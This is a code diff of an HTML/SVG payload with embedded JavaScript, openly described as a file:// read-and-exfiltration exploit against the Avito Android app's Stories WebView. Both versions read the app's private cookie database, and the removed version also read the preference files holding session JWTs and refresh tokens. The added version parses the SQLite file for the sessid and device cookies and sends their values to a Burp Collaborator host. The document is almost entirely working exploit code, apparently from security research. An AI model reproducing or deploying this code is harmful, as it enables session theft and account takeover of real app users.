@@ -12,51 +12,19 @@ html,body{margin:0;padding:0;width:100%;height:100%;background:#fff;overflow:hid
 <body>
 <a id="l" href="#" download></a>
 <textarea id="svg" style="display:none">
-<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" viewBox="0 0 900 560">
-<rect width="900" height="560" fill="#fff"/>
+<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" viewBox="0 0 900 420">
+<rect width="900" height="420" fill="#fff"/>
 <text id="s" x="10" y="34" font-size="20" font-weight="bold" fill="#000">INIT</text>
 <text id="u" x="10" y="64" font-size="13" fill="#000">INIT</text>
 <script type="text/javascript"><![CDATA[
 /*
-  Avito 238.0 - Stories PowerWebView file:// read + exfil
-  Targets:
-    1) /data/data/com.avito.android/app_webview/Default/Cookies
-       (real WebView cookie store; live .avito.ru sessid JWT, plaintext)
-    2) /data/data/com.avito.android/shared_prefs/com.avito.android_preferences.xml
-       (native session JWT, refresh_token, profile_id - full ATO)
-    3) /data/data/com.avito.android/shared_prefs/com.avito.android_CookieStore.xml
-       (app cookie store: u, h_u, _avisc, 1f_uid)
-  Exfil: chunked base64url beacons to Burp Collaborator.
+  Avito 238.0 - Stories PowerWebView file:// read
+  Steals only the three cookies used for the browser session:
+    sessid, f, X-RemoteDeviceId
+  Sends each value plus its SHA-256 fingerprint to the Collaborator.
 */
 var O = 'https://4gli0khtwf2z8ky1eh8zwrj0zr5it9hy.oastify.com';
-var CHUNK = 2000;
 var L = '';
-
-var TARGETS = [
-  {
-    name: 'Cookies',
-    paths: [
-      'file:///data/data/com.avito.android/app_webview/Default/Cookies',
-      'file:///data/user/0/com.avito.android/app_webview/Default/Cookies',
-      'file:///data/data/com.avito.android/app_webview/Default/Network/Cookies',
-      'file:///data/data/com.avito.android/app_webview/Cookies'
-    ]
-  },
-  {
-    name: 'com.avito.android_preferences.xml',
-    paths: [
-      'file:///data/data/com.avito.android/shared_prefs/com.avito.android_preferences.xml',
-      'file:///data/user/0/com.avito.android/shared_prefs/com.avito.android_preferences.xml'
-    ]
-  },
-  {
-    name: 'com.avito.android_CookieStore.xml',
-    paths: [
-      'file:///data/data/com.avito.android/shared_prefs/com.avito.android_CookieStore.xml',
-      'file:///data/user/0/com.avito.android/shared_prefs/com.avito.android_CookieStore.xml'
-    ]
-  }
-];
 
 function status(s){
   try{ document.getElementById('s').textContent = s; }catch(e){}
@@ -78,47 +46,6 @@ function log(s){
   }catch(e){}
 }
 
-function hasAscii(bytes, str){
-  var n = str.length, c0 = str.charCodeAt(0);
-  outer:
-  for(var i=0;i<=bytes.length-n;i++){
-    if(bytes[i] !== c0) continue;
-    for(var j=1;j<n;j++){
-      if(bytes[i+j] !== str.charCodeAt(j)) continue outer;
-    }
-    return true;
-  }
-  return false;
-}
-
-function fnv(bytes){
-  var h = 0x811c9dc5;
-  for(var i=0;i<bytes.length;i++){
-    h ^= bytes[i];
-    h = (h * 0x01000193) >>> 0;
-  }
-  return ('00000000' + h.toString(16)).slice(-8);
-}
-
-function b64url(bytes){
-  var s = '', CH = 0x8000;
-  for(var i=0;i<bytes.length;i+=CH){
-    s += String.fromCharCode.apply(null, bytes.subarray(i, i+CH));
-  }
-  return btoa(s).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
-}
-
-function xhrBuf(u, cb){
-  var x = new XMLHttpRequest();
-  x.open('GET', u, true);
-  x.responseType = 'arraybuffer';
-  x.onload = function(){
-    cb(x.response ? new Uint8Array(x.response) : null);
-  };
-  x.onerror = function(){ cb(null); };
-  x.send();
-}
-
 function fire(path, qs){
   if(typeof fetch !== 'function'){
     try{ var im = new Image(); im.src = O + path + '?' + qs; }catch(e){}
@@ -131,167 +58,187 @@ function fire(path, qs){
   }).then(function(){ return true; }).catch(function(){ return false; });
 }
 
-function prepare(name, u, bytes){
-  return new Promise(function(resolve){
-    var info = {name:name, path:u, len:bytes.length};
-    info.enc = b64url(bytes);
-    info.n = Math.ceil(info.enc.length / CHUNK);
-    info.hex = '';
-    for(var i=0;i<24 && i<bytes.length;i++){
-      info.hex += ('0' + bytes[i].toString(16)).slice(-2);
+function xhrBuf(u, cb){
+  var x = new XMLHttpRequest();
+  x.open('GET', u, true);
+  x.responseType = 'arraybuffer';
+  x.onload = function(){ cb(x.response ? new Uint8Array(x.response) : null); };
+  x.onerror = function(){ cb(null); };
+  x.send();
+}
+
+function varint(b, p){
+  var v = 0, i = 0;
+  while(i < 9){
+    var c = b[p + i]; i++;
+    if(i === 9){ v = ((v << 8) | c) >>> 0; break; }
+    v = ((v << 7) | (c & 0x7f)) >>> 0;
+    if((c & 0x80) === 0) break;
+  }
+  return { v: v, len: i };
+}
+
+function readText(b, s, l){
+  var r = '';
+  for(var i=0;i<l;i++) r += String.fromCharCode(b[s + i]);
+  return r;
+}
+
+function parseCookies(b){
+  var pageSize = (b[16] << 8) | b[17];
+  if(pageSize === 1) pageSize = 65536;
+  var pageCount = (((b[28] << 24) | (b[29] << 16) | (b[30] << 8) | b[31]) >>> 0);
+  var out = {};
+  var wanted = { 'sessid': 1, 'f': 1, 'X-RemoteDeviceId': 1 };
+  for(var p=2;p<=pageCount;p++){
+    var off = (p - 1) * pageSize;
+    if(b[off] !== 0x0d) continue;
+    var n = (b[off + 3] << 8) | b[off + 4];
+    for(var i=0;i<n;i++){
+      var cp = (b[off + 8 + 2*i] << 8) | b[off + 9 + 2*i];
+      var pos = off + cp;
+      var pl = varint(b, pos); pos += pl.len;
+      if(pl.v > pageSize) continue;
+      var rid = varint(b, pos); pos += rid.len;
+      var recStart = pos;
+      var hs = varint(b, recStart);
+      var bodyPos = recStart + hs.v;
+      var types = [];
+      var q = recStart + hs.len;
+      while(q < bodyPos){
+        var st = varint(b, q); types.push(st.v); q += st.len;
+      }
+      var vals = [];
+      var bp = bodyPos;
+      for(var t=0;t<types.length;t++){
+        var typ = types[t], len = 0, isText = false;
+        if(typ === 0) len = 0;
+        else if(typ >= 1 && typ <= 4) len = typ;
+        else if(typ === 5) len = 6;
+        else if(typ === 6 || typ === 7) len = 8;
+        else if(typ === 8 || typ === 9) len = 0;
+        else if(typ >= 12){
+          if(typ % 2 === 0) len = (typ - 12) / 2;
+          else { len = (typ - 13) / 2; isText = true; }
+        }
+        vals.push(isText ? readText(b, bp, len) : null);
+        bp += len;
+      }
+      var name = vals[3], value = vals[4];
+      if(name && value && wanted[name]) out[name] = value;
     }
-    info.sqlite = bytes.length > 15 && bytes[0]===0x53 && bytes[1]===0x51 &&
-                  bytes[2]===0x4c && bytes[3]===0x69;
-    info.sessid = hasAscii(bytes, 'sessid');
-    info.avito  = hasAscii(bytes, '.avito.ru');
-    info.jwt    = hasAscii(bytes, 'eyJ');
-    info.fnv    = fnv(bytes);
-    var done = function(){ resolve(info); };
+  }
+  return out;
+}
+
+function hex(buf){
+  var a = new Uint8Array(buf), h = '';
+  for(var i=0;i<a.length;i++) h += ('0' + a[i].toString(16)).slice(-2);
+  return h;
+}
+
+function digest(bytes){
+  return new Promise(function(resolve){
     if(window.crypto && crypto.subtle && crypto.subtle.digest){
       crypto.subtle.digest('SHA-256', bytes).then(function(buf){
-        var a = new Uint8Array(buf), h = '';
-        for(var i=0;i<a.length;i++) h += ('0' + a[i].toString(16)).slice(-2);
-        info.sha = h;
-        done();
-      }).catch(done);
+        resolve(hex(buf));
+      }).catch(function(){ resolve(null); });
     }else{
-      done();
-    }
-  });
-}
-
-function readOne(t, pi){
-  return new Promise(function(resolve){
-    if(pi >= t.paths.length){
-      log('FAIL ' + t.name);
       resolve(null);
-      return;
     }
-    var u = t.paths[pi];
-    status('READ ' + t.name);
-    log('READ ' + t.name + ' #' + pi);
-    xhrBuf(u, function(b){
-      if(b && b.length > 0){
-        log('OK ' + t.name + ' ' + b.length + 'B');
-        prepare(t.name, u, b).then(resolve);
-      }else{
-        log('NO ' + t.name + ' #' + pi);
-        readOne(t, pi + 1).then(resolve);
-      }
-    });
   });
 }
 
-function metaQs(info){
-  var q = 'f=' + encodeURIComponent(info.name) +
-          '&path=' + encodeURIComponent(info.path) +
-          '&bytes=' + info.len +
-          '&b64=' + info.enc.length +
-          '&chunks=' + info.n +
-          '&hex=' + info.hex +
-          '&sqlite=' + (info.sqlite?1:0) +
-          '&sessid=' + (info.sessid?1:0) +
-          '&avito=' + (info.avito?1:0) +
-          '&jwt=' + (info.jwt?1:0) +
-          '&enc=b64url' +
-          '&fnv=' + info.fnv;
-  if(info.sha) q += '&sha256=' + info.sha;
-  return q;
+function digestStr(str){
+  var b = new Uint8Array(str.length);
+  for(var i=0;i<str.length;i++) b[i] = str.charCodeAt(i) & 0xff;
+  return digest(b);
 }
 
-function sendFiles(files, fi){
-  if(fi >= files.length){
-    status('ALL DONE');
-    log('ALL DONE');
-    return;
+function b64url(str){
+  return btoa(str).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+}
+
+function postBody(text){
+  /* primary: plain-text POST body (copy-paste directly from Burp) */
+  var primary;
+  if(typeof fetch !== 'function'){
+    primary = Promise.resolve(true);
+  }else{
+    primary = fetch(O + '/beacon', {
+      method: 'POST',
+      mode: 'no-cors',
+      cache: 'no-store',
+      credentials: 'omit',
+      headers: { 'Content-Type': 'text/plain;charset=UTF-8' },
+      body: text
+    }).then(function(){ return true; }).catch(function(){ return false; });
   }
-  var info = files[fi];
-  status('SEND ' + info.name + ' (' + (fi+1) + '/' + files.length + ')');
-  log('SEND ' + info.name + ' n=' + info.n);
+  /* fallback: same text as base64url in a GET, easy to decode */
+  fire('/beacon64', 'd=' + b64url(text));
+  return primary;
+}
 
-  var q = metaQs(info);
-  var jobs = [fire('/meta', q)];
+function start(bytes){
+  var vals = parseCookies(bytes);
+  var names = ['sessid', 'f', 'X-RemoteDeviceId'];
+  var found = 0;
+  for(var i=0;i<names.length;i++){ if(vals[names[i]]) found++; }
+  status('DB ' + bytes.length + 'B ' + found + '/3');
+  log('DB ' + bytes.length + 'B found=' + found);
 
-  for(var i=0;i<info.n;i++){
-    (function(idx){
-      setTimeout(function(){
-        jobs.push(fire('/f', 'f=' + encodeURIComponent(info.name) +
-                           '&i=' + idx + '&n=' + info.n +
-                           '&d=' + info.enc.substr(idx*CHUNK, CHUNK)));
-        log('FIRE ' + info.name + ' ' + (idx+1) + '/' + info.n);
-      }, 40*idx);
-    })(i);
-  }
+  digest(bytes).then(function(dbSha){
+    fire('/meta', 'f=Cookies&bytes=' + bytes.length + '&found=' + found +
+                   '&sha256=' + (dbSha || ''));
 
-  setTimeout(function(){
-    Promise.all(jobs).then(function(res){
-      var failed = [];
-      for(var k=1;k<res.length;k++){
-        if(!res[k]) failed.push(k-1);
-      }
-      log('SENT ' + info.name + ' fails=' + failed.length);
-      if(!res[0]) fire('/meta', q);
-
-      function finish(still){
-        var dq = 'f=' + encodeURIComponent(info.name) +
-                 '&n=' + info.n +
-                 '&bytes=' + info.len +
-                 '&fails=' + still.join(',') +
-                 '&fnv=' + info.fnv;
-        if(info.sha) dq += '&sha256=' + info.sha;
-        return fire('/done', dq).then(function(){
-          log('DONE ' + info.name + ' fails=' + still.length);
-          sendFiles(files, fi + 1);
-        });
-      }
-
-      if(failed.length){
-        var retryJobs = [];
-        for(var r=0;r<failed.length;r++){
-          (function(idx){
-            retryJobs.push(fire('/f', 'f=' + encodeURIComponent(info.name) +
-                                      '&i=' + idx + '&n=' + info.n +
-                                      '&d=' + info.enc.substr(idx*CHUNK, CHUNK)));
-          })(failed[r]);
-        }
-        return Promise.all(retryJobs).then(function(rr){
-          var still = [];
-          for(var r=0;r<rr.length;r++){
-            if(!rr[r]) still.push(failed[r]);
-          }
-          return finish(still);
-        });
-      }
-      return finish(failed);
+    var tasks = names.map(function(name){
+      var v = vals[name] || '';
+      if(!v) return Promise.resolve({ name: name, value: '', hash: '' });
+      return digestStr(v).then(function(h){
+        return { name: name, value: v, hash: h || '' };
+      });
     });
-  }, 40*info.n + 300);
-}
 
-function collectAll(){
-  var chain = Promise.resolve();
-  var files = [];
-  TARGETS.forEach(function(t){
-    chain = chain.then(function(){
-      return readOne(t, 0).then(function(info){
-        if(info) files.push(info);
+    Promise.all(tasks).then(function(items){
+      var body = 'db_bytes=' + bytes.length + '\n' +
+                 'db_sha256=' + (dbSha || '') + '\n' +
+                 'found=' + found + '\n';
+      items.forEach(function(it){
+        if(!it.value){
+          body += it.name + '_missing=1\n';
+          log(it.name + ' MISSING');
+          return;
+        }
+        body += it.name + '_len=' + it.value.length + '\n';
+        body += it.name + '_sha256=' + it.hash + '\n';
+        body += it.name + '=' + it.value + '\n';
+        log(it.name + ' len=' + it.value.length + ' sha=' + (it.hash ? it.hash.slice(0,12) : '?'));
+      });
+
+      postBody(body).then(function(ok){
+        status('DONE ' + found + '/3');
+        log('POST ' + (ok ? 'ok' : 'fail'));
+        log('DONE ' + found + '/3');
       });
     });
   });
-  chain.then(function(){
-    if(!files.length){
-      status('ALL READ FAIL');
-      fire('/fail', 'reason=read');
-      return;
-    }
-    sendFiles(files, 0);
-  });
 }
 
-log('START');
 try{ StoriesInterface.viewReady(true); log('viewReady ok'); }
 catch(e){ log('viewReady ERR'); }
-/* give the app's startup cookie sync a moment, so sessid is fresh */
-setTimeout(collectAll, 2000);
+
+/* app startup syncs the WebView cookies; give it a moment */
+setTimeout(function(){
+  xhrBuf('file:///data/data/com.avito.android/app_webview/Default/Cookies', function(b){
+    if(b && b.length > 0){
+      start(b);
+    }else{
+      status('READ FAIL');
+      log('READ FAIL');
+      fire('/fail', 'reason=read');
+    }
+  });
+}, 2000);
 ]]></script>
 </svg>
 
